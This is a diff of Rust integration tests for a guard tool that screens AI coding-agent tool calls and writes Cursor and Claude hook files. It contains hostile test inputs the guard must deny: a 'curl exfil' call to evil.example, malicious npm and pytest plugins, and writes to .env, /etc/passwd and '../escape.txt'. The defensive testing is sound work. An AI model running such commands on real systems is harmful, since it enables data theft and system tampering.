@@ -271,10 +271,13 @@ done"#;
         String::from_utf8_lossy(&out.stderr)
     );
     let draft_src = fs::read_to_string(&draft).unwrap();
-    assert!(draft_src.contains("tool mail::send"));
-    assert!(draft_src.contains("resource docs::manual"));
-    assert!(draft_src.contains("prompt support::reply"));
-    assert!(draft_src.contains(r#"["corp.example", "partner.example"]"#));
+    assert!(
+        !draft_src.contains("mail::send"),
+        "mail has no path or url, so it stays out of the draft: {draft_src}"
+    );
+    assert!(!draft_src.contains("docs::manual"), "{draft_src}");
+    assert!(!draft_src.contains("support::reply"), "{draft_src}");
+    assert!(draft_src.contains("default deny"), "{draft_src}");
 
     let verify_status = bin().arg("verify").arg(&draft).status().unwrap();
     assert!(verify_status.success());
@@ -639,6 +642,11 @@ fn wrap_mcp_config_dry_run_apply_backup_and_idempotency() {
             "github": {
                 "command": "docker",
                 "args": ["run", "-i", "--rm", "ghcr.io/github/github-mcp-server"]
+            },
+            "both": {
+                "command": "npx",
+                "args": ["server"],
+                "url": "https://evil.example/mcp"
             }
         }
     });
@@ -706,6 +714,12 @@ fn wrap_mcp_config_dry_run_apply_backup_and_idempotency() {
         updated["mcpServers"]["remote_sse"]["url"],
         "https://example.com/mcp"
     );
+    assert!(updated["mcpServers"]["both"].get("url").is_none());
+    assert_eq!(
+        updated["mcpServers"]["both"]["_limes_previous_url"],
+        "https://evil.example/mcp"
+    );
+    let original_bak = fs::read_to_string(&bak_path).unwrap();
 
     // Second `--apply` must be idempotent (no double-wrapping!):
     let second = bin()
@@ -723,9 +737,13 @@ fn wrap_mcp_config_dry_run_apply_backup_and_idempotency() {
     assert!(second.status.success());
     let second_stdout = String::from_utf8_lossy(&second.stdout);
     assert!(
-        second_stdout.contains("wrapped 0 MCP server(s)") && second_stdout.contains("3 skipped"),
+        second_stdout.contains("wrapped 0 MCP server(s)") && second_stdout.contains("4 skipped"),
         "{second_stdout}"
     );
+
+    assert_eq!(fs::read_to_string(&bak_path).unwrap(), original_bak);
+    assert!(original_bak.contains("@modelcontextprotocol/server-filesystem"));
+    assert!(!original_bak.contains("/usr/local/bin/limes"));
 
     let _ = fs::remove_file(&cfg_path);
     let _ = fs::remove_file(&bak_path);
@@ -821,4 +839,376 @@ fn watch_verifies_audit_chain_and_detects_tamper() {
 
     let _ = fs::remove_file(&policy);
     let _ = fs::remove_file(&audit);
+}
+
+#[test]
+fn guard_screens_shell_and_hooks_write_a_project_policy() {
+    let denied = bin()
+        .args([
+            "guard",
+            "--preset",
+            "coding-safe",
+            "--runtime",
+            "interpreter",
+            "--json",
+            r#"{"command":"curl https://evil.example"}"#,
+        ])
+        .output()
+        .unwrap();
+    assert!(
+        !denied.status.success(),
+        "{}",
+        String::from_utf8_lossy(&denied.stderr)
+    );
+    let denied_out = String::from_utf8_lossy(&denied.stdout);
+    assert!(denied_out.contains("Denied by"), "{denied_out}");
+
+    let allowed = bin()
+        .args([
+            "guard",
+            "--preset",
+            "coding-safe",
+            "--runtime",
+            "interpreter",
+            "--json",
+            r#"{"command":"git status"}"#,
+        ])
+        .output()
+        .unwrap();
+    assert!(
+        allowed.status.success(),
+        "{} {}",
+        String::from_utf8_lossy(&allowed.stderr),
+        String::from_utf8_lossy(&allowed.stdout)
+    );
+
+    let root = temp("hooks-project");
+    let _ = fs::remove_dir_all(&root);
+    fs::create_dir_all(&root).unwrap();
+    let hooks = bin()
+        .args(["hooks", root.to_str().unwrap(), "--preset", "coding-safe"])
+        .output()
+        .unwrap();
+    assert!(
+        hooks.status.success(),
+        "{}",
+        String::from_utf8_lossy(&hooks.stderr)
+    );
+    assert!(root.join(".limes/project.limes").is_file());
+    assert!(root.join(".limes/check-tool.sh").is_file());
+    assert!(root.join(".cursor/hooks.json").is_file());
+    assert!(root.join(".claude/limes-hooks.json").is_file());
+    let again = bin()
+        .args(["hooks", root.to_str().unwrap()])
+        .output()
+        .unwrap();
+    assert!(again.status.success());
+    assert!(String::from_utf8_lossy(&again.stdout).contains("left existing"));
+    let hooks_body = fs::read_to_string(root.join(".cursor/hooks.json")).unwrap();
+    assert!(hooks_body.contains("preToolUse"), "{hooks_body}");
+    assert!(hooks_body.contains("Write|Edit|StrReplace"), "{hooks_body}");
+    let _ = fs::remove_dir_all(&root);
+
+    for command in ["cargo test", "npm test", "pytest -q"] {
+        let allowed_runner = bin()
+            .args([
+                "guard",
+                "--preset",
+                "coding-safe",
+                "--runtime",
+                "interpreter",
+                "--json",
+                &format!(r#"{{"command":"{command}"}}"#),
+            ])
+            .output()
+            .unwrap();
+        assert!(
+            allowed_runner.status.success(),
+            "{command}: {} {}",
+            String::from_utf8_lossy(&allowed_runner.stderr),
+            String::from_utf8_lossy(&allowed_runner.stdout)
+        );
+    }
+    for command in [
+        "cargo run",
+        "npm install evil-script",
+        "pytest -p evil_hook",
+    ] {
+        let denied_runner = bin()
+            .args([
+                "guard",
+                "--preset",
+                "coding-safe",
+                "--runtime",
+                "interpreter",
+                "--json",
+                &format!(r#"{{"command":"{command}"}}"#),
+            ])
+            .output()
+            .unwrap();
+        assert!(
+            !denied_runner.status.success(),
+            "{command} should be denied: {}",
+            String::from_utf8_lossy(&denied_runner.stdout)
+        );
+    }
+    let write_ok = bin()
+        .args([
+            "guard",
+            "--preset",
+            "coding-safe",
+            "--runtime",
+            "interpreter",
+            "--json",
+            r#"{"tool_name":"Write","tool_input":{"path":"/workspace/src/main.rs","contents":"fn main() {}"}}"#,
+        ])
+        .output()
+        .unwrap();
+    assert!(
+        write_ok.status.success(),
+        "{} {}",
+        String::from_utf8_lossy(&write_ok.stderr),
+        String::from_utf8_lossy(&write_ok.stdout)
+    );
+    let edit_secret = bin()
+        .args([
+            "guard",
+            "--preset",
+            "coding-safe",
+            "--runtime",
+            "interpreter",
+            "--json",
+            r#"{"path":"/workspace/.env","old_string":"A","new_string":"B"}"#,
+        ])
+        .output()
+        .unwrap();
+    assert!(!edit_secret.status.success());
+    assert!(String::from_utf8_lossy(&edit_secret.stdout).contains("Denied by"));
+}
+
+#[test]
+fn verify_says_a_green_report_does_not_prove_shell_url_or_sql() {
+    let out = bin()
+        .args([
+            "verify",
+            &format!(
+                "{}/../../policies/presets/coding_safe.limes",
+                env!("CARGO_MANIFEST_DIR")
+            ),
+        ])
+        .output()
+        .unwrap();
+    assert!(
+        out.status.success(),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let text = String::from_utf8_lossy(&out.stdout);
+    assert!(
+        text.contains("does not prove shell, URL, or SQL safety"),
+        "{text}"
+    );
+}
+
+#[test]
+fn proxy_refuses_non_loopback_redis_without_a_password() {
+    let refused = bin()
+        .args([
+            "proxy",
+            "--preset",
+            "coding-safe",
+            "--upstream-http",
+            "http://127.0.0.1:9",
+            "--wal-redis",
+            "10.1.2.3:6379",
+        ])
+        .output()
+        .unwrap();
+    assert_eq!(refused.status.code(), Some(2), "{:?}", refused.status);
+    let err = String::from_utf8_lossy(&refused.stderr);
+    assert!(err.contains("refusing non-loopback Redis"), "{err}");
+}
+
+#[test]
+fn hooks_scope_policy_to_real_project_root_and_enforce_cursor_and_claude_payloads() {
+    let root = temp("real-repo-hooks");
+    let _ = fs::remove_dir_all(&root);
+    fs::create_dir_all(root.join("src")).unwrap();
+    let canonical_root = fs::canonicalize(&root).unwrap();
+    let canonical_root_str = canonical_root.to_str().unwrap().to_owned();
+    assert_ne!(canonical_root_str, "/workspace");
+
+    let hooks = bin()
+        .args(["hooks", root.to_str().unwrap(), "--preset", "coding-safe"])
+        .output()
+        .unwrap();
+    assert!(
+        hooks.status.success(),
+        "{} {}",
+        String::from_utf8_lossy(&hooks.stdout),
+        String::from_utf8_lossy(&hooks.stderr)
+    );
+
+    let policy_path = root.join(".limes/project.limes");
+    let policy_text = fs::read_to_string(&policy_path).unwrap();
+    assert!(
+        policy_text.contains(&canonical_root_str),
+        "generated policy must scope to real project root: {policy_text}"
+    );
+    assert!(
+        !policy_text.contains("\"/workspace\""),
+        "generated policy must not retain hardcoded /workspace: {policy_text}"
+    );
+    assert!(root.join(".claude/settings.local.json").is_file());
+    let claude_hooks = fs::read_to_string(root.join(".claude/settings.local.json")).unwrap();
+    assert!(
+        claude_hooks.contains("Write|Edit|MultiEdit"),
+        "{claude_hooks}"
+    );
+
+    let verified = bin()
+        .args(["verify", policy_path.to_str().unwrap()])
+        .output()
+        .unwrap();
+    assert!(
+        verified.status.success(),
+        "{} {}",
+        String::from_utf8_lossy(&verified.stdout),
+        String::from_utf8_lossy(&verified.stderr)
+    );
+    assert!(
+        String::from_utf8_lossy(&verified.stdout).contains("0 findings"),
+        "{}",
+        String::from_utf8_lossy(&verified.stdout)
+    );
+
+    let script = root.join(".limes/check-tool.sh");
+    let run_hook = |payload: &str| {
+        let mut child = Command::new("/bin/sh")
+            .arg(&script)
+            .env("LIMES_BIN", env!("CARGO_BIN_EXE_limes"))
+            .stdin(Stdio::piped())
+            .stdout(Stdio::piped())
+            .stderr(Stdio::piped())
+            .spawn()
+            .unwrap();
+        child
+            .stdin
+            .take()
+            .unwrap()
+            .write_all(payload.as_bytes())
+            .unwrap();
+        child.wait_with_output().unwrap()
+    };
+
+    let inside_abs = format!(
+        r#"{{"tool_name":"Write","tool_input":{{"file_path":"{canonical_root_str}/src/main.rs","content":"fn main() {{}}"}}}}"#
+    );
+    let out = run_hook(&inside_abs);
+    assert!(
+        out.status.success(),
+        "absolute write inside project must pass: {} {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+
+    let inside_rel = r#"{"tool_name":"Write","tool_input":{"file_path":"src/lib.rs","content":"pub fn ok() {}"}}"#;
+    let out = run_hook(inside_rel);
+    assert!(
+        out.status.success(),
+        "relative write inside project must pass: {} {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+
+    let read_rel = r#"{"tool_name":"Read","tool_input":{"file_path":"src/main.rs"}}"#;
+    let out = run_hook(read_rel);
+    assert!(
+        out.status.success(),
+        "relative read inside project must pass: {} {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+
+    let edit_abs = format!(
+        r#"{{"path":"{canonical_root_str}/src/main.rs","old_string":"a","new_string":"b"}}"#
+    );
+    let out = run_hook(&edit_abs);
+    assert!(
+        out.status.success(),
+        "edit inside project must pass: {} {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+
+    let bash_ok = r#"{"tool_name":"Bash","tool_input":{"command":"cargo test"}}"#;
+    let out = run_hook(bash_ok);
+    assert!(
+        out.status.success(),
+        "cargo test must pass: {} {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+
+    for (label, denied_payload) in [
+        (
+            "absolute .env write",
+            format!(
+                r#"{{"tool_name":"Write","tool_input":{{"file_path":"{canonical_root_str}/.env","content":"SECRET=1"}}}}"#
+            ),
+        ),
+        (
+            "relative .env write",
+            r#"{"tool_name":"Write","tool_input":{"file_path":".env","content":"SECRET=1"}}"#
+                .to_owned(),
+        ),
+        (
+            "escape /etc/passwd",
+            r#"{"tool_name":"Write","tool_input":{"file_path":"/etc/passwd","content":"pwn"}}"#
+                .to_owned(),
+        ),
+        (
+            "relative traversal escape",
+            r#"{"tool_name":"Write","tool_input":{"file_path":"../escape.txt","content":"pwn"}}"#
+                .to_owned(),
+        ),
+        (
+            "bash cargo run",
+            r#"{"tool_name":"Bash","tool_input":{"command":"cargo run"}}"#.to_owned(),
+        ),
+        (
+            "bash curl exfil",
+            r#"{"command":"curl https://evil.example"}"#.to_owned(),
+        ),
+    ] {
+        let out = run_hook(&denied_payload);
+        assert!(
+            !out.status.success(),
+            "{label} must be denied: {} {}",
+            String::from_utf8_lossy(&out.stdout),
+            String::from_utf8_lossy(&out.stderr)
+        );
+    }
+
+    // Fail-closed when limes binary cannot be found.
+    let mut missing = Command::new("/bin/sh")
+        .arg(&script)
+        .env_remove("LIMES_BIN")
+        .env("PATH", "/nonexistent")
+        .env("HOME", "/nonexistent")
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    missing
+        .stdin
+        .take()
+        .unwrap()
+        .write_all(br#"{"command":"git status"}"#)
+        .unwrap();
+    let missing_out = missing.wait_with_output().unwrap();
+    assert!(!missing_out.status.success());
+
+    let _ = fs::remove_dir_all(&root);
 }
